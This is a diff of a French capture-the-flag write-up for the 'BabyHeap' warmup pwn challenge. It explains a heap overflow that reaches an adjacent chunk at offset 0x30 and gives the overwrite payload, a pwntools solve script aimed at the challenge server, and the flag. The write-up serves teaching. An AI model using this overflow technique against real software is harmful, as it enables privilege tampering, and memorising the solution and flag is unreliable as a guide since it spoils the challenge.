@@ -1,21 +1,10 @@
 # BabyHeap — Warmup (pwn)
 
-- **ID :** 79
-- **Catégorie :** warmup
-- **Type :** dynamic
-- **Service :** `nc warmup-baby-heap.challenges.bsides.shellmates.club 12003`
-- **Fichiers fournis :** `dist.zip` (`main.c`, `Dockerfile`, binaire `chall`)
-- **Flag :** `shellmates{h34p_chunks_l1v3_n3xt_d00r_t00}`
+BabyHeap est un challenge de warmup pwn (id 79, dynamic) de l'auteur t4k1, exposé sur `nc warmup-baby-heap.challenges.bsides.shellmates.club 12003`. L'archive `dist.zip` fournit `main.c`, un `Dockerfile` et le binaire `chall`. L'énoncé tient en une phrase : « Write a short bio. Only admin gets the flag. » Le flag final est `shellmates{h34p_chunks_l1v3_n3xt_d00r_t00}`.
 
-## 1. Contexte et énoncé
+## Une bio qui déborde sur le compte voisin
 
-> Write a short bio. Only admin gets the flag.
-
-Le programme alloue un tampon pour une biographie (`bio`), puis un compte
-(`acc`) initialisé à `"guest"`. Il lit notre bio, puis affiche le nom du compte
-et donne le flag si ce nom vaut `"admin"`. Le code source est fourni.
-
-## 2. Analyse du code
+Le programme alloue un tampon pour une biographie (`bio`), puis un compte (`acc`) initialisé à `"guest"`. Il lit notre bio, affiche le nom du compte et donne le flag si ce nom vaut `"admin"`. Le code source fourni est le suivant :
 
 ```c
 struct account {
@@ -47,29 +36,20 @@ int main(void) {
 }
 ```
 
-Le bug est classique : `bio` fait 32 octets (`malloc(0x20)`) mais on lit
-`0x100` octets avec `read`. C'est un **heap buffer overflow**.
+Le bug est classique : `bio` fait 32 octets (`malloc(0x20)`) mais on lit `0x100` octets avec `read`. C'est un **heap buffer overflow**. Les deux allocations sont faites l'une après l'autre sans libération : sur le tas, les deux blocs sont contigus. En débordant `bio`, on atteint donc le contenu de `acc->user`.
 
-Les deux allocations sont faites l'une après l'autre sans libération : sur la
-pile de l'allocateur (le *heap*), les deux blocs sont contigus. En débordant
-`bio`, on atteint donc le contenu de `acc->user`.
+![Ghidra — décompilation de main() pour BabyHeap](img/bsides/ghidra-babyheap.png)
 
-### Taille réelle des blocs
+*Capture Ghidra : `main()` lit une bio puis vérifie `acc->user` pour appeler `win()`.*
 
-Attention à ne pas raisonner uniquement avec la taille demandée à `malloc`.
-Sur glibc x86-64 (ici Ubuntu 24.04, glibc 2.39) :
+## Pourquoi l'offset est 0x30 et pas 0x20
 
-- `malloc(0x20)` réserve un chunk de taille `0x30` (en-tête de 0x10 octets
-  compris, avec alignement sur 16 octets) ;
-- `malloc(sizeof(struct account))` = `malloc(0x10)` réserve un chunk de taille
-  `0x20`.
+Il ne faut pas raisonner uniquement avec la taille demandée à `malloc`. Sur glibc x86-64 (ici Ubuntu 24.04, glibc 2.39) :
 
-L'espace utilisateur de `bio` commence à `chunk_bio + 0x10`. Le chunk suivant
-(`acc`) commence à `chunk_bio + 0x30`, et son espace utilisateur à
-`chunk_bio + 0x40`. Il y a donc **0x30 octets entre `bio` et `acc->user`**.
+- `malloc(0x20)` réserve un chunk de taille `0x30`, en-tête de `0x10` octets compris, avec alignement sur 16 octets ;
+- `malloc(sizeof(struct account))` = `malloc(0x10)` réserve un chunk de taille `0x20`.
 
-On peut le vérifier empiriquement en local avec un faux `flag.txt`, en testant
-plusieurs offsets :
+L'espace utilisateur de `bio` commence à `chunk_bio + 0x10`. Le chunk suivant (`acc`) commence à `chunk_bio + 0x30`, et son espace utilisateur à `chunk_bio + 0x40`. Il y a donc **0x30 octets entre `bio` et `acc->user`**. On peut le vérifier empiriquement en local avec un faux `flag.txt`, en testant plusieurs offsets :
 
 | Offset avant `"admin"` | Résultat affiché | Interprétation |
 |---|---|---|
@@ -78,64 +58,53 @@ plusieurs offsets :
 | `0x30` | `admin` puis flag | offset correct |
 | `0x38` | `AAAAAAAAadmin` | on a écrit au milieu de `acc->user` |
 
-À l'offset `0x30`, on écrase aussi l'en-tête du chunk `acc` (entre `bio` et
-`acc->user`) avec des `A`. Ce n'est pas grave ici : après le débordement, le
-programme n'appelle plus `malloc`/`free` ; il se contente de lire `acc->user`
-avec `strcmp` et `printf`.
+À l'offset `0x30`, on écrase aussi l'en-tête du chunk `acc` (entre `bio` et `acc->user`) avec des `A`. Ce n'est pas grave ici : après le débordement, le programme n'appelle plus `malloc`/`free` ; il se contente de lire `acc->user` avec `strcmp` et `printf`.
 
-![Ghidra — décompilation de main() pour BabyHeap](img/bsides/ghidra-babyheap.png)
+## Écrire "admin" dans le chunk voisin
 
-*Capture Ghidra : `main()` lit un bio puis vérifie `acc->user` pour appeler `win()`.*
-
-## 3. Exploitation
-
-Payload : `b"A" * 0x30 + b"admin\x00"`.
-
-Le `\x00` final est important : `strcmp` compare des chaînes terminées par un
-octet nul. Si l'on envoie un saut de ligne ou plus d'octets après `"admin"`,
-la chaîne ne vaut plus exactement `"admin"`.
-
-Script complet dans `challenges/warmup/babyheap/solve.py` :
-
-```python
-from pwn import *
-
-p = remote("warmup-baby-heap.challenges.bsides.shellmates.club", 12003)
-p.recvuntil(b"Bio: ")
-p.send(b"A" * 0x30 + b"admin\x00")
-print(p.recvall(timeout=5).decode(errors="replace"))
-```
-
-Sortie obtenue :
+Le payload est donc `b"A" * 0x30 + b"admin\x00"`. Le `\x00` final est important : `strcmp` compare des chaînes terminées par un octet nul. Si l'on envoie un saut de ligne ou des octets supplémentaires après `"admin"`, la chaîne ne vaut plus exactement `"admin"`. Avec ce payload, le programme affiche `Logged in as: admin`, la comparaison réussit et `win()` vide `flag.txt` sur la sortie :
 
 ```text
 Logged in as: admin
 shellmates{h34p_chunks_l1v3_n3xt_d00r_t00}
 ```
 
-## 4. Pourquoi ça marche
+## Le script complet
 
-`read(0, bio, 0x100)` écrit au-delà des 32 octets utiles de `bio` et traverse
-l'en-tête du chunk voisin. À l'offset `0x30`, on tombe sur `acc->user`, qui
-contenait `"guest"`. On le remplace par `"admin\0"`, puis le programme
-affiche `acc->user` et compare `strcmp(acc->user, "admin") == 0` : la condition
-est vraie, `win()` affiche le flag.
+Le script de résolution, `challenges/warmup/babyheap/solve.py`, gère un mode local avec l'argument `local` et se connecte sinon au service distant. Il attend le prompt `Bio: `, envoie le payload et récupère toute la sortie avant d'extraire le flag au format `shellmates{...}` :
 
-## 5. Pièges de débutant
+```python
+#!/usr/bin/env python3
+from pwn import *
+import sys, os, re
+os.chdir(os.path.dirname(os.path.abspath(__file__)))
 
-- **Utiliser `0x20` comme offset.** `malloc(0x20)` ne signifie pas que le bloc
-  suivant commence 0x20 octets plus loin dans l'espace utilisateur : il faut
-  compter les métadonnées et l'alignement des chunks.
-- **Oublier le terminateur nul après `"admin"`.** Avec un `\n`, on obtient
-  `"admin\n"`, et `strcmp` avec `"admin"` échoue.
-- **S'inquiéter d'avoir corrompu l'en-tête du chunk.** C'est normal de
-  l'écraser en débordant ; il faut simplement vérifier qu'aucune opération
-  heap n'a lieu ensuite. Ici, c'est le cas.
-- **Croire qu'il faut un `free` ou un pointeur à détourner.** Le challenge
-  repose uniquement sur la contiguïté des allocations et sur la comparaison
-  qui suit.
+context.log_level = 'info'
 
-## 6. Fichiers produits
+HOST = "warmup-baby-heap.challenges.bsides.shellmates.club"
+PORT = 12003
 
-- `challenges/warmup/babyheap/solve.py` — exploit testé contre le service distant
-- `challenges/warmup/babyheap/chall` — binaire extrait de `dist.zip`
+def main():
+    if len(sys.argv) > 1 and sys.argv[1] == "local":
+        p = process("./chall")
+    else:
+        p = remote(HOST, PORT)
+    # bio = malloc(0x20) puis acc = malloc(0x10), adjacents.
+    # read(0, bio, 0x100) déborde sur acc : offset 0x30 jusqu'à acc->user.
+    p.recvuntil(b"Bio: ")
+    p.send(b"A" * 0x30 + b"admin\x00")
+    out = p.recvall(timeout=5)
+    print(out.decode(errors="replace"))
+    m = re.search(rb"shellmates\{[^}]+\}", out)
+    if m:
+        print("FLAG:", m.group().decode())
+
+if __name__ == "__main__":
+    main()
+```
+
+## Le flag
+
+```text
+shellmates{h34p_chunks_l1v3_n3xt_d00r_t00}
+```
